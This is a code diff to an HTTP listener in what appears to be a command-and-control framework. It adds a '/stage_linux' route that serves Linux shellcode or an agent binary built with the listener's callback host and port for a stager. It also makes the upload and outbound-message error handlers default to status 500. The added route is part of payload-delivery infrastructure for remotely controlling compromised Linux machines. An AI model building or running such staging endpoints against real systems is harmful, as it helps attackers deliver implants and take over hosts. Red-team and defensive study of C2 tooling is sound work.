@@ -149,6 +149,19 @@ class HttpListener(BaseListener):
             except Exception as e:
                 return Response(str(e), status=500, mimetype="text/plain")
 
+        @app.route("/stage_linux", methods=["GET"])
+        def serve_stage_linux():
+            """Serve the Linux ELF agent binary for the Linux ASM stager."""
+            try:
+                from paradigm.server.stagers.shellcode_linux import get_linux_shellcode
+                raw = get_linux_shellcode(
+                    agent_ip=self.callback_host,
+                    agent_port=self.callback_port,
+                )
+                return Response(raw, mimetype="application/octet-stream")
+            except Exception as e:
+                return Response(str(e), status=500, mimetype="text/plain")
+
         _scripts_dir = Path(__file__).resolve().parent.parent / "scripts"
 
         @app.route("/scripts/<name>", methods=["GET"])
@@ -162,7 +175,7 @@ class HttpListener(BaseListener):
             data = request.get_json(silent=True) or {}
             result = self.handle_upload(data)
             if "error" in result:
-                code = result.pop("code")
+                code = result.pop("code", 500)
                 return jsonify(result), code
             return jsonify(result)
 
@@ -213,7 +226,7 @@ class HttpListener(BaseListener):
                 return jsonify({"error": "expected JSON object"}), 400
             result = self.handle_outwards(data)
             if isinstance(result, dict) and "error" in result:
-                code = result.pop("code")
+                code = result.pop("code", 500)
                 return jsonify(result), code
             return jsonify({"status": "ok"})
 
